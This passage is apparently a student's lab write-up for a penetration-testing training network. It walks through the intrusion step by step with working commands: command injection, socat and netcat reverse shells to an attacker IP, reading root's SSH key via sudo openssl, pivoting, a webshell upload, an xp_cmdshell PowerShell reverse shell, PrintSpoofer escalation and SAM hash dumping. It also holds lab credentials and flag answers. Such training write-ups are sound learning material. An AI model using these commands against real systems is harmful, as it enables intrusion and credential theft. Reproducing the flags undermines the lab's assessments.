+against ‘ ‘ (space), or even the URL encoded version of it ‘%20’ .
+
+[img: Figure 38.1 — Lab execution and output verification (Page 38)]
+Figure 38.1 — Lab execution and output verification (Page 38)
+
+[img: Figure 38.2 — Lab execution and output verification (Page 38)]
+Figure 38.2 — Lab execution and output verification (Page 38)
+
+[img: Figure 38.3 — Lab execution and output verification (Page 38)]
+Figure 38.3 — Lab execution and output verification (Page 38)
+
+We will instead use the ‘$IFS’ or ‘Internal Field Separator’ – environment
+variable which exists in unix-like which serves as character(s) used to split input
+into words. By default, $IFS contains a space, a tab, and a newline character .
+So we will attempt the parameter: ‘127.0.0.1%0acat${IFS}00112233_flag.txt’
+
+[img: Figure 39.1 — Lab execution and output verification (Page 39)]
+Figure 39.1 — Lab execution and output verification (Page 39)
+
+### Initial Access
+
+Lab Question (Page 40): Submit the contents of the flag.txt file in the /home/srvadm directory.
+
+Flag / Answer: `b447c27a00e3a348881b0030177000cd`
+
+#### Technical Methodology & Exploit Execution:
+
+we continue from where we left of in the last question (the command
+injection establishement in ‘monitoring.inlanefreight.local’) – we will use
+‘socat’ to establish reverse shell to the pwnbox. First let’s confirm ‘socat’ indeed
+exists in the target machine, we will use the payload:
+‘127.0.0.1%0awhich${IFS}socat’:
+
+Here it is.
+Now, let’s initiate netcat listener in the pwnbox:
+
+```
+1
+nc -lnvp 4444
+```
+
+And on the repeater, we enter the payload:
+‘127.0.0.1%0asocat${IFS}TCP4:10.10.14.135:4444${IFS}EXEC:bash’
+
+[img: Figure 40.1 — Lab execution and output verification (Page 40)]
+Figure 40.1 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.2 — Lab execution and output verification (Page 40)]
+Figure 40.2 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.3 — Lab execution and output verification (Page 40)]
+Figure 40.3 — Lab execution and output verification (Page 40)
+
+The Response box is empty.. but checking the listener:
+
+We got shell! Now without the restrictions interferrences:
+
+We can obtain the flag at once.
+
+[img: Figure 41.1 — Lab execution and output verification (Page 41)]
+Figure 41.1 — Lab execution and output verification (Page 41)
+
+[img: Figure 41.2 — Lab execution and output verification (Page 41)]
+Figure 41.2 — Lab execution and output verification (Page 41)
+
+### Post-Exploitation Persistence
+
+Lab Question (Page 42): Escalate privileges on the target host and submit the contents of the flag.txt file in the /root directory.
+
+Flag / Answer: `a34985b5976072c3c148abc751671302`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off in the previous question (obtaining
+reverses shell to ‘monitoring.inlanefreight.local’) – first let’s try to improve our
+terminal, using socat.
+First let’s initiate socat listener on out attacker machine:
+
+```
+1
+socat file:`tty`,raw,echo=0 tcp-listen:4445
+```
+
+Now on the shell we obtained, let’s run the command:
+
+```
+1
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane
+```
+
+tcp:10.10.14.135:4445
+here Is the target reverse shell screenshot:
+
+With the command is marked with the red arrow.
+
+And on the listener attacking machine:
+
+We have a second shell.
+The reason we did this is to obtain a much better, more comfortable terminal.
+
+[img: Figure 42.1 — Lab execution and output verification (Page 42)]
+Figure 42.1 — Lab execution and output verification (Page 42)
+
+[img: Figure 42.2 — Lab execution and output verification (Page 42)]
+Figure 42.2 — Lab execution and output verification (Page 42)
+
+[img: Figure 42.3 — Lab execution and output verification (Page 42)]
+Figure 42.3 — Lab execution and output verification (Page 42)
+
+*note – we can also use
+
+```
+1
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+To improve the terminal (locally, without second listener), but while it is better
+than the original terminal, it is inferior to the socat terminal.
+From the section ‘But we’re going to try something a bit different using Socat. The reason
+for doing this is to get a proper terminal so we can run commands like su, sudo, ssh, use
+command completion, and open a text editor if needed.’ . *
+Much better.
+Let’s run
+id
+to see to what groups we belong:
+
+We belong to the group ‘adm’.
+Looking to Linux Privilege Escalation writeup, section ‘Privileged Groups’ (page
+3) – adm group can access to /var/log.
+We will use the tool aureport (which should be pre installed in the target
+machine, we can always confirm with ‘which aureport’). To work through the
+system logs and get us a summarized output of it:
+aureport –tty | less
+
+[img: Figure 43.1 — Lab execution and output verification (Page 43)]
+Figure 43.1 — Lab execution and output verification (Page 43)
+
+[img: Figure 43.2 — Lab execution and output verification (Page 43)]
+Figure 43.2 — Lab execution and output verification (Page 43)
+
+We can observe in lines 3 and 4 there was a login with the credentials:
+‘srvadm:ILFreightnixadm!’
+Ok let’s exit from the ‘less’ mode with entering ‘q’ , and then we can su our way
+to ‘sevadm’:
+su srvadm
+and entering the password
+
+Let’s get proper shell with ‘bash’:
+
+And check what sudo privileges we have with
+
+```
+1
+sudo -l
+```
+
+[img: Figure 44.1 — Lab execution and output verification (Page 44)]
+Figure 44.1 — Lab execution and output verification (Page 44)
+
+[img: Figure 44.2 — Lab execution and output verification (Page 44)]
+Figure 44.2 — Lab execution and output verification (Page 44)
+
+[img: Figure 44.3 — Lab execution and output verification (Page 44)]
+Figure 44.3 — Lab execution and output verification (Page 44)
+
+We can run /use/bin/openssl with root privileges.
+Looking at openssl privileges escalation methods, there are several possible
+ways, we will use the file read:
+
+Where LFILE=/root/flag.txt
+LFILE=/root/flag.txt
+
+```
+1
+sudo openssl enc -in "$LFILE"
+```
+
+[img: Figure 45.1 — Lab execution and output verification (Page 45)]
+Figure 45.1 — Lab execution and output verification (Page 45)
+
+[img: Figure 45.2 — Lab execution and output verification (Page 45)]
+Figure 45.2 — Lab execution and output verification (Page 45)
+
+[img: Figure 45.3 — Lab execution and output verification (Page 45)]
+Figure 45.3 — Lab execution and output verification (Page 45)
+
+### Internal Information Gathering
+
+Lab Question (Page 46): Mount an NFS share and find a flag.txt file. Submit the contents as your answer.
+
+Flag / Answer: `bf22a1d0acfca4af517e1417a80e92d1`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off in the previous question (obtaining
+/root/flag.txt from ‘monitoring.inlanefreight.local’ initial access) – we will need
+to investigate the root access further, let’s use the same sudo method to read
+root’s private ssh key: ‘/root/.ssh/id_rsa’
+LFILE=’/root/.ssh/id_rsa’
+
+```
+1
+sudo openssl enc -in "$LFILE"
+```
+
+*make sure there are quotation marks around the file path, unlike last time. *
+And here is the beginning of the key:
+
+The whole key can be accessed here, for a direct access to root ssh, without
+redoing all of the prior steps, if needed.
+Let’s put it in a file called ‘id_rsa’ in the attacking pwnbox, set the chmod to 600
+
+```
+1
+touch id_rsa
+```
+
+```
+1
+2
+echo '<private_key content>' > id_rsa
+chmod 600 id_rsa
+```
+
+- *
+
+[img: Figure 46.1 — Lab execution and output verification (Page 46)]
+Figure 46.1 — Lab execution and output verification (Page 46)
+
+[img: Figure 46.2 — Lab execution and output verification (Page 46)]
+Figure 46.2 — Lab execution and output verification (Page 46)
+
+[img: Figure 46.3 — Lab execution and output verification (Page 46)]
+Figure 46.3 — Lab execution and output verification (Page 46)
+
+And then:
+
+```
+1
+ssh -i ./id_rsa root@monitoring.inlanefreight.local
+```
+
+*
+*
+
+We have a root shell!
+
+Now, let’s run
+route -n
+to observe different networks the target machine is part of:
+
+The one relevant for us is the interface ‘ens192’ , with the network address of
+‘172.16.0.0/16’, let’s examine that network and see what we can find.
+
+Now, the target machine lacks the tools that might be required for proper
+examination, so we will establish pivoting from the attacking pwnbox to the
+target network through the target machine, that we now know (from the ssh
+shell) its called ‘dmz01’ – so we can directly communicate with any machine
+within the target network, from our pwnbox.
+
+[img: Figure 47.1 — Lab execution and output verification (Page 47)]
+Figure 47.1 — Lab execution and output verification (Page 47)
+
+[img: Figure 47.2 — Lab execution and output verification (Page 47)]
+Figure 47.2 — Lab execution and output verification (Page 47)
+
+[img: Figure 47.3 — Lab execution and output verification (Page 47)]
+Figure 47.3 — Lab execution and output verification (Page 47)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+sshuttle -r root@monitoring.inlanefreight.local 172.16.8.0/24 --ssh-cmd="ssh -i id_rsa"
+```
+
+basically running the ssh with the sshuttle and gain the pivoting on the subnet
+‘172.16.8.0/24 (a subnet of ens192 marked above).:
+
+Now – sshuttle forwards TCP connections only, it means pinging devices in the
+internal network WILL NOT WORK with sshuttle.
+
+[img: Figure 48.1 — Lab execution and output verification (Page 48)]
+Figure 48.1 — Lab execution and output verification (Page 48)
+
+We will get to the shuttle later on, first let’s run a network scan – for that we
+will go back to the terminal with the established root ssh, and run the script:
+for i in $(seq 254); do ping 172.16.8.$i -c1 -W1 & done |
+
+```
+1
+grep from
+```
+
+*make sure to use it from the root ssh we established, as it will not work from
+the pwnbox, even with the sshuttle (because ping doesn’t uses TCP but ICMP ,
+and sshuttle handles TCP traffic):
+
+Running
+
+```
+1
+ifconfig ens192
+```
+
+Will tell us that the dmz01 IP on the internal network is ‘172.16.8.120’ .
+*it can also be observed in the ssh welcome message. *
+
+Next, still in the ‘dmz01’ – put the found IP’s in a file called ‘alive_hosts’ (there
+is no ‘nano’ text editor in ‘dmz01’ so we can either use ‘vim’ text editor, or
+bring it from the pwnbox, either way it should look like this:
+
+*** at real time during doing the module, I couldn’t figure out how to use
+nmap scan with shuttle, however revisiting the module months later – using
+
+```
+1
+nmap scan with shuttle requires the use of the flags '-sT' and '-Pn'.
+```
+
+We will now proceed with the second 2 – Ligolo, which will be used to get the
+solution. ***
+
+[img: Figure 49.1 — Lab execution and output verification (Page 49)]
+Figure 49.1 — Lab execution and output verification (Page 49)
+
+[img: Figure 49.2 — Lab execution and output verification (Page 49)]
+Figure 49.2 — Lab execution and output verification (Page 49)
+
+[img: Figure 49.3 — Lab execution and output verification (Page 49)]
+Figure 49.3 — Lab execution and output verification (Page 49)
+
+Method 2 – Ligolo:
+*** first – disclaimer – I’ve actually tried that method first (before the sshuttle)
+– the released files can be downloaded here. Now – by the time of this writeup
+writing (8.8.2024), there is the newest 0.7-alpha version, released 3 days ago:
+
+Which by the time of this writing is NOT YET OPERATIONAL:
+
+Still a lot of bugs (which I’ve encountered myself).
+We will instead scroll download and use Ligolo-ng v0.6.2:
+
+An explanation on Ligolo can also be found in Active Directory Enumeration &
+Attacks writeup I made (pages 89-93), however in that writeup the ligolo was
+implemented on windows target machine, and not Linux target machine like in
+here – so the Ligolo setting will be covered here in full.
+***
+
+[img: Figure 50.1 — Lab execution and output verification (Page 50)]
+Figure 50.1 — Lab execution and output verification (Page 50)
+
+[img: Figure 50.2 — Lab execution and output verification (Page 50)]
+Figure 50.2 — Lab execution and output verification (Page 50)
+
+[img: Figure 50.3 — Lab execution and output verification (Page 50)]
+Figure 50.3 — Lab execution and output verification (Page 50)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+scp -i id_rsa agent.gz
+```
+
+root@monitoring.inlanefreight.local:/root
+*where id_rsa is the private key, agent.gz is the transferred file and ‘/root’ is
+the destination’s path. *
+pwnbox:
+
+dmz01:
+
+Let’s extract it on the dmz01 using the command:
+
+```
+1
+tar -xvf agent.gz
+```
+
+[img: Figure 51.1 — Lab execution and output verification (Page 51)]
+Figure 51.1 — Lab execution and output verification (Page 51)
+
+[img: Figure 51.2 — Lab execution and output verification (Page 51)]
+Figure 51.2 — Lab execution and output verification (Page 51)
+
+[img: Figure 51.3 — Lab execution and output verification (Page 51)]
+Figure 51.3 — Lab execution and output verification (Page 51)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+chmod u+x agent
+```
+
+Now the agent is ready to be executed, but we will not execute it yet.
+
+On the pwnbox, let’s extract the proxy.gz in a similar manner:
+
+```
+1
+tar -xvf proxy.gz
+```
+
+*in the pwnbox the proxy file already should have execution permission, but if
+it doesn’t – run ‘chmod u+x proxy’ . *
+
+Next we need to ready the tunnel, we will use the commands:
+
+```
+1
+2
+3
+sudo ip tuntap add user <attacking-box-user> mode tun ligolo
+sudo ip link set ligolo up
+sudo ip route add 172.16.8.0/24 dev ligolo
+```
+
+*remember that ‘172.16.8.0/24’ is the target network address. *
+*for more explanations about the commands: - go to this video. *
+
+[img: Figure 52.1 — Lab execution and output verification (Page 52)]
+Figure 52.1 — Lab execution and output verification (Page 52)
+
+[img: Figure 52.2 — Lab execution and output verification (Page 52)]
+Figure 52.2 — Lab execution and output verification (Page 52)
+
+[img: Figure 52.3 — Lab execution and output verification (Page 52)]
+Figure 52.3 — Lab execution and output verification (Page 52)
+
+[img: Figure 52.4 — Lab execution and output verification (Page 52)]
+Figure 52.4 — Lab execution and output verification (Page 52)
+
+Then, we run the proxy:
+
+```
+1
+./proxy -selfcert
+```
+
+Now we are ready to run the agent in dmz01:
+
+```
+1
+./agent -connect <attacker-IP>:11601 -ignore-cert
+```
+
+And on the proxy – we will get agent joined:
+
+But the pivoting is not ready yet – on the ligolo proxy CLI we will enter the
+commands:
+session
+1
+start
+
+[img: Figure 53.1 — Lab execution and output verification (Page 53)]
+Figure 53.1 — Lab execution and output verification (Page 53)
+
+[img: Figure 53.2 — Lab execution and output verification (Page 53)]
+Figure 53.2 — Lab execution and output verification (Page 53)
+
+[img: Figure 53.3 — Lab execution and output verification (Page 53)]
+Figure 53.3 — Lab execution and output verification (Page 53)
+
+#### Technical Methodology & Exploit Execution:
+
+fping -asgq 172.16.8.0/24 > alive_hosts.txt
+
+[img: Figure 54.1 — Lab execution and output verification (Page 54)]
+Figure 54.1 — Lab execution and output verification (Page 54)
+
+[img: Figure 54.2 — Lab execution and output verification (Page 54)]
+Figure 54.2 — Lab execution and output verification (Page 54)
+
+[img: Figure 54.3 — Lab execution and output verification (Page 54)]
+Figure 54.3 — Lab execution and output verification (Page 54)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+nmap --open -iL alive_hosts.txt -sV -sT p -1-10000
+```
+
+[img: Figure 55.1 — Lab execution and output verification (Page 55)]
+Figure 55.1 — Lab execution and output verification (Page 55)
+
+[img: Figure 55.2 — Lab execution and output verification (Page 55)]
+Figure 55.2 — Lab execution and output verification (Page 55)
+
+[img: Figure 55.3 — Lab execution and output verification (Page 55)]
+Figure 55.3 — Lab execution and output verification (Page 55)
+
+172.16.8.3 is the Domain controller, it is running Active Directory related
+Services (Kerberos, LDAP , etc..).
+172.16.8.20 runs SMB, rpc, RDP , nlockmgr and http website.
+172.16.8.50 runs SMB, RPC, RDP and http proxy in port 8080.
+
+We will go with the 172.16.8.20 nlockmgr server (port 2049).
+Nlockmgr service is a service that its purpose is to make sure only one client at
+a time accesses the server resources – NFS (network file system).
+For further details about the server, you can find it in the Footprinting module
+writeup I made, page 34.
+
+[img: Figure 56.1 — Lab execution and output verification (Page 56)]
+Figure 56.1 — Lab execution and output verification (Page 56)
+
+[img: Figure 56.2 — Lab execution and output verification (Page 56)]
+Figure 56.2 — Lab execution and output verification (Page 56)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+showmount -e 172.16.8.20
+```
+
+There is this this file system ‘DEV01’, accessible by everyone.
+Let’s mount it on our pwnbox, we will use the commands:
+
+```
+1
+2
+3
+sudo mkdir -p DEV01
+sudo mount -t nfs 172.16.8.20:/DEV01 DEV01
+ls -la DEV01
+```
+
+Here is our flag:
+
+[img: Figure 57.1 — Lab execution and output verification (Page 57)]
+Figure 57.1 — Lab execution and output verification (Page 57)
+
+[img: Figure 57.2 — Lab execution and output verification (Page 57)]
+Figure 57.2 — Lab execution and output verification (Page 57)
+
+[img: Figure 57.3 — Lab execution and output verification (Page 57)]
+Figure 57.3 — Lab execution and output verification (Page 57)
+
+### Exploitation & Privilege Escalation
+
+Lab Question (Page 58): Retrieve the contents of the SAM database on the DEV01 host. Submit the NT hash of the administrator user as your answer .
+
+Flag / Answer: `0e20798f695ab0d04bc138b22344cea8`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off from the previous question
+(establishing pivot from the pwnbox to the target network via ‘dmz01’)
+We will go to the 172.16.8.20 http service, let’s enter it in the browser:
+
+It is a DNN - DotNetDuke (basically .NET version of wordpress)
+Let’s attempt to register a user:
+
+And we are getting this message:
+
+[img: Figure 58.1 — Lab execution and output verification (Page 58)]
+Figure 58.1 — Lab execution and output verification (Page 58)
+
+[img: Figure 58.2 — Lab execution and output verification (Page 58)]
+Figure 58.2 — Lab execution and output verification (Page 58)
+
+[img: Figure 58.3 — Lab execution and output verification (Page 58)]
+Figure 58.3 — Lab execution and output verification (Page 58)
+
+Our registered user is awaiting for Administrator verification, which we will not
+are going to get.
+We will have to use another way.
+Now, the sections’s guide provide for us the Admiinistrator credentials,
+‘Administrator:D0tn31Nuk3R0ck$$@123’.
+Let’s login (first enter the red-marked login button on the top-right corner, and
+then enter the credentials in the login box):
+
+And we are in:
+
+We proceed to the settings icon:
+
+[img: Figure 59.1 — Lab execution and output verification (Page 59)]
+Figure 59.1 — Lab execution and output verification (Page 59)
+
+[img: Figure 59.2 — Lab execution and output verification (Page 59)]
+Figure 59.2 — Lab execution and output verification (Page 59)
+
+And select ‘SQL Console’:
+
+First we will enable cmd command in the sql query, for that we will run the
+sequence of commands:
+
+[img: Figure 60.1 — Lab execution and output verification (Page 60)]
+Figure 60.1 — Lab execution and output verification (Page 60)
+
+[img: Figure 60.2 — Lab execution and output verification (Page 60)]
+Figure 60.2 — Lab execution and output verification (Page 60)
+
+EXEC sp_configure ‘show advanced options’, ‘1’
+RECONFIGURE
+EXEC sp_configure ‘xp_cmdshell’, ‘1’
+RECONFIGURE
+
+When that is enabled, let’s run
+xp_cmdshell ‘whoami’
+to see what user we are in :
+
+We are the user ‘sqlexpress’ on ‘DEV01’ (‘172.16.8.20’, as established in the last
+question, it can be confirmed with the command ‘xp_cmdshell ‘hostname’’).
+
+[img: Figure 61.1 — Lab execution and output verification (Page 61)]
+Figure 61.1 — Lab execution and output verification (Page 61)
+
+[img: Figure 61.2 — Lab execution and output verification (Page 61)]
+Figure 61.2 — Lab execution and output verification (Page 61)
+
+‘sqlexpress’ user cannot retrieve SAM. To retrieve the contents of SAM, we will
+have to elevate our privileges.
+First let’s obtain reverse shell to ‘sqlexpress’, the usual method of using
+‘revshell’ payload generator and then using xp_cmdshell with powershell
+reverse shell command will not work to the pwnbox, so we will have to find
+another way to obtain RCE.
+We will use 2 methods, method 1 is use the website interface to get a
+webshell, method 2 is to use the sql CLI to get a reverse shell to the ‘dmz01’
+(we can not initiate reverse shell to the pwnbox as the ‘DEV01’ routing is not
+configured to get its networking there)
+Method 1:
+Let’s move to ‘Security’ tab:
+
+Then in the page:
+
+To More, and then:
+
+[img: Figure 62.1 — Lab execution and output verification (Page 62)]
+Figure 62.1 — Lab execution and output verification (Page 62)
+
+[img: Figure 62.2 — Lab execution and output verification (Page 62)]
+Figure 62.2 — Lab execution and output verification (Page 62)
+
+MOTE SECURITY SETTINGS.
+
+In it:
+
+*
+*
+
+We scroll down to ‘Allowable File Extension’ , and see what file formats are
+allowed to be uploaded. We will add the formats: ‘asp, aspx’ (active server
+page, active server page extended, they are used to for the server to generate
+dynamic html content to the client):
+
+Among their functions, they can be used to execute code on the server side.
+We will use that to obtain our reverse shell.
+So let’s save the settings:
+
+[img: Figure 63.1 — Lab execution and output verification (Page 63)]
+Figure 63.1 — Lab execution and output verification (Page 63)
+
+[img: Figure 63.2 — Lab execution and output verification (Page 63)]
+Figure 63.2 — Lab execution and output verification (Page 63)
+
+[img: Figure 63.3 — Lab execution and output verification (Page 63)]
+Figure 63.3 — Lab execution and output verification (Page 63)
+
+[img: Figure 63.4 — Lab execution and output verification (Page 63)]
+Figure 63.4 — Lab execution and output verification (Page 63)
+
+When that’s done, we will go to:
+`http://172.16.8.20/admin/file-management`
+and select ‘Upload Files’:
+
+The file we will upload is this asp webshell.
+Let’s enter it in the browser  →  right click the page  →  select ‘Save Page As’:
+
+[img: Figure 64.1 — Lab execution and output verification (Page 64)]
+Figure 64.1 — Lab execution and output verification (Page 64)
+
+[img: Figure 64.2 — Lab execution and output verification (Page 64)]
+Figure 64.2 — Lab execution and output verification (Page 64)
+
+[img: Figure 64.3 — Lab execution and output verification (Page 64)]
+Figure 64.3 — Lab execution and output verification (Page 64)
+
+We will save it as ‘webshell.asp’.
+
+Back to the file upload page:
+
+We will click to browse (or drag) the saved webshell.asp.
+And confirm the page is indeed uploaded:
+
+[img: Figure 65.1 — Lab execution and output verification (Page 65)]
+Figure 65.1 — Lab execution and output verification (Page 65)
+
+[img: Figure 65.2 — Lab execution and output verification (Page 65)]
+Figure 65.2 — Lab execution and output verification (Page 65)
+
+[img: Figure 65.3 — Lab execution and output verification (Page 65)]
+Figure 65.3 — Lab execution and output verification (Page 65)
+
+We will right click it, and select ‘Get URL’:
+
+We copy the result:
+
+Replace the ‘ver’ parameter with ‘cmd’ , and let’s try to run ‘whoami’:
+
+We can also use the input box in the top of the page to run commands.
+Now, we will stop here and proceed on method 2 using the ‘dmz01’ and te tool
+‘netcat’ . However, if the target machine does not has netcat, we can use this
+method.
+
+[img: Figure 66.1 — Lab execution and output verification (Page 66)]
+Figure 66.1 — Lab execution and output verification (Page 66)
+
+[img: Figure 66.2 — Lab execution and output verification (Page 66)]
+Figure 66.2 — Lab execution and output verification (Page 66)
+
+[img: Figure 66.3 — Lab execution and output verification (Page 66)]
+Figure 66.3 — Lab execution and output verification (Page 66)
+
+Method 2:
+Let’s initiate another ssh connection to ‘dmz01’
+*reminder:
+
+```
+1
+ssh -i ./id_rsa root@monitoring.inlanefreight.local
+```
+
+*
+Once in, we will initiate netcat there (which is preinstalled on the target
+machine) (if netcat is not installed, you may proceed with method 1, simply
+method 2 is faster):
+
+```
+1
+nc -lnvp 4444
+```
+
+And on the sql interface, we will use ‘revshell’:
+
+```
+1
+Set the IP for dmz internal interface IP: '172.16.8.120', port 4444. And select Powershell #3 (Base64)
+```
+
+[img: Figure 67.1 — Lab execution and output verification (Page 67)]
+Figure 67.1 — Lab execution and output verification (Page 67)
+
+[img: Figure 67.2 — Lab execution and output verification (Page 67)]
+Figure 67.2 — Lab execution and output verification (Page 67)
+
+[img: Figure 67.3 — Lab execution and output verification (Page 67)]
+Figure 67.3 — Lab execution and output verification (Page 67)
+
+#### Technical Methodology & Exploit Execution:
+
+xp_cmdshell ‘powershell -e “<base64 payload>”’
+
+And run the script, on the sql CLI we will get error message:
+
+But on the netcat listener
+
+We have a shell!
+Let’s run
+
+```
+1
+whoami
+```
+
+and
+
+```
+1
+whoami /priv
+```
+
+to determine who we are and our privileges:
+
+[img: Figure 68.1 — Lab execution and output verification (Page 68)]
+Figure 68.1 — Lab execution and output verification (Page 68)
+
+[img: Figure 68.2 — Lab execution and output verification (Page 68)]
+Figure 68.2 — Lab execution and output verification (Page 68)
+
+[img: Figure 68.3 — Lab execution and output verification (Page 68)]
+Figure 68.3 — Lab execution and output verification (Page 68)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+scp -i id_rsa PrintSpoofer64.exe
+```
+
+root@monitoring.inlanefreight.local:/root
+
+```
+1
+scp -i id_rsa nc64.exe
+```
+
+root@monitoring.inlanefreight.local:/root
+
+now we will get the executables from ‘dmz01’ to ‘DEV01’.
+We will open another ssh session to ‘dmz01’
+
+[img: Figure 69.1 — Lab execution and output verification (Page 69)]
+Figure 69.1 — Lab execution and output verification (Page 69)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+cd C:\Windows\Temp
+```
+
+```
+1
+iwr -uri http://172.16.8.120:20000/PrintSpoofer64.exe -outfile PrintSpoofer64.exe
+```
+
+```
+1
+iwr -uri http://172.16.8.120:20000/nc64.exe -outfile
+```
+
+nc64.exe
+
+now when both are ready, we will initiate another ssh to dmz01(!),
+in it – we will set netcat listener to port 4445:
+
+```
+1
+nc -lnvp 4445
+```
+
+That listener will accept the system reverse shell from DEV01.
+
+And on DEV01 existing reverse shell, we will run the PrintSpoofer exploit,
+generating system reverse shell to the port 4445 listener on dmz01, using the
+command:
+.\PrintSpoofer64.exe -c “.\nc64.exe 172.16.8.120 4445 -e
+
+```
+1
+cmd"
+```
+
+[img: Figure 70.1 — Lab execution and output verification (Page 70)]
+Figure 70.1 — Lab execution and output verification (Page 70)
+
+And on the nc 4445 listener:
+
+We have a system reverse shell!
+Let’s make it powershell:
+
+And cd our way to ‘C:\DotNetNuke\Portals\0’:
+
+```
+1
+cd C:\DotNetNuke\Portals\0
+```
+
+This path serves as
+`http://172.16.8.20/admin/file-management`
+root directory:
+
+[img: Figure 71.1 — Lab execution and output verification (Page 71)]
+Figure 71.1 — Lab execution and output verification (Page 71)
+
+[img: Figure 71.2 — Lab execution and output verification (Page 71)]
+Figure 71.2 — Lab execution and output verification (Page 71)
+
+[img: Figure 71.3 — Lab execution and output verification (Page 71)]
+Figure 71.3 — Lab execution and output verification (Page 71)
+
+[img: Figure 71.4 — Lab execution and output verification (Page 71)]
+Figure 71.4 — Lab execution and output verification (Page 71)
+
+Whatever is in the path, will be available to download to the pwnbox from this
+page.
+We will need to download the files SYSTEM, SAM, SECURITY (which are fully
+detailed in ‘Windows Privilege Escalation’ page 90).
+We will use the commands:
+
+```
+1
+2
+3
+reg save HKLM\SAM .\SAM
+reg save HKLM\SECURITY .\SECURITY
+reg save HKLM\SYSTEM .\SYSTEM
+```
+
+Now, as the URL only permits download files with certain extensions, let’s give
+the files ‘png’ extensions, we will remove the extensions on the pwnbox.
+
+```
+1
+2
+3
+mv SAM SAM.png
+mv SECURITY SECURITY.png
+mv SYSTEM SYSTEM.png
+```
+
+[img: Figure 72.1 — Lab execution and output verification (Page 72)]
+Figure 72.1 — Lab execution and output verification (Page 72)
+
+[img: Figure 72.2 — Lab execution and output verification (Page 72)]
+Figure 72.2 — Lab execution and output verification (Page 72)
+
+refresh the page:
+
+Here are the files.
+Let’s download them to the pwnbox:
+
+(yes, we will have to it one by one).
+
+On the saving page we will remove the ‘png’ extension.
+
+[img: Figure 73.1 — Lab execution and output verification (Page 73)]
+Figure 73.1 — Lab execution and output verification (Page 73)
+
+[img: Figure 73.2 — Lab execution and output verification (Page 73)]
+Figure 73.2 — Lab execution and output verification (Page 73)
+
+[img: Figure 73.3 — Lab execution and output verification (Page 73)]
+Figure 73.3 — Lab execution and output verification (Page 73)
+
+Lab Question (Page 74): Escalate privileges on the DEV01 host. Submit the contents of the flag.txt file on the Administrator Desktop.
+
+Flag / Answer: `K33p_0n_sp00fing!`
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+secretsdump.py -system SYSTEM -security SECURITY -sam SAM
+```
+
+local
+to use the tool ‘secretsdump.py’ extract the hashes from the files
+
+Lab Question: Escalate privileges on the DEV01 host. Submit the contents of the flag.txt file on the Administrator Desktop.
+
+Flag / Answer: `K33p_0n_sp00fing!`
+
+#### Technical Methodology & Exploit Execution:
+
+On the system reverse shell obtained in the previous question, we
+simply cat the flag:
+
+```
+1
+cat C:\Users\Administrator\Desktop\flag.txt
+```
+
+[img: Figure 74.1 — Lab execution and output verification (Page 74)]
+Figure 74.1 — Lab execution and output verification (Page 74)
+
+[img: Figure 74.2 — Lab execution and output verification (Page 74)]
+Figure 74.2 — Lab execution and output verification (Page 74)
+
+[img: Figure 74.3 — Lab execution and output verification (Page 74)]
+Figure 74.3 — Lab execution and output verification (Page 74)
+
+### Lateral Movement
+
+Lab Question (Page 75): Find a backup script that contains the password for the backupadm user. Submit this user’s password as your answer .
+
+Flag / Answer: `!qazXSW@`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off from the previous question
+(establishing system shell on ‘DEV01’) – we are given the credentials of
+‘hporter:Gr8hambino!’, supposedly from the LSA content.
+
+Now, we will start Active Directory enumeration.
+In the website, we will add the extension of ‘ps.1’ to the list of allowed
+extensions (the method for doing that was thoroughly covered in the previous
+question)
+`http://172.16.8.20`
+
+and when ‘ps1’ Files are upload eligible, we will download to the pwnbox
+PowerView.ps1
+We will use the
+`http://172.16.8.20/admin/file-management`
+interface to upload the PowerView to ‘C:\DotNetNuke\Portals\0’ in DEV01.
+(again, the method for doing that was thoroughly covered in the previous
+question).
+
+Once the tool is ready to use in the DEV01 reverse shell, we will inspect for the
+user ‘hporter’ rights within the active directory, we will use the sequence of
+commands:
+
+```
+1
+2
+3
+Import-Module .\PowerView.ps1
+
+$sid = Convert-NameToSid hporter
+```
+
+```
+1
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+Invoke-Command -ComputerName ACADEMY-AEN-DEV01 -ScriptBlock { Get-LocalGroupMember -Group 'Remote Desktop Users' }
+```
+
+We can observe that all Domain Users (‘hporter’ included), can RDP to DEV01.
+
+[img: Figure 76.1 — Lab execution and output verification (Page 76)]
+Figure 76.1 — Lab execution and output verification (Page 76)
+
+[img: Figure 76.2 — Lab execution and output verification (Page 76)]
+Figure 76.2 — Lab execution and output verification (Page 76)
+
+Well, Let’s RDP:
+
+```
+1
+xfreerdp /v:172.16.8.20 /u:hporter /p:Gr8hambino! /dynamic-resolution
+```
+
+When RDP , we get this terminal
+Let’s set it to powershell:
+
+```
+1
+powershell then cd to C:\DotNetNuke\Portals\0
+```
+
+```
+1
+cd C:\DotNetNuke\Portals\0
+```
+
+load the Powerview module (yes, it has to be done again as it is a different
+session), and change ‘ssmalls’ password:
+
+```
+1
+Import-Module .\PowerView.ps1
+```
+
+```
+1
+Set-DomainUserPassword -Identity ssmalls -AccountPassword (ConvertTo-SecureString 'jonsnow' -AsPlainText -Force ) -Verbose
+```
+
+Password changed! Now ‘ssmalls’ password’s is ‘jonsnow’
+
+[img: Figure 77.1 — Lab execution and output verification (Page 77)]
+Figure 77.1 — Lab execution and output verification (Page 77)
+
+[img: Figure 77.2 — Lab execution and output verification (Page 77)]
+Figure 77.2 — Lab execution and output verification (Page 77)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+crackmapexec smb 172.16.8.3 -u ssmalls -p jonsnow --shares
+```
+
+We have in that address (which we can observe its name is ‘DC01’ the share
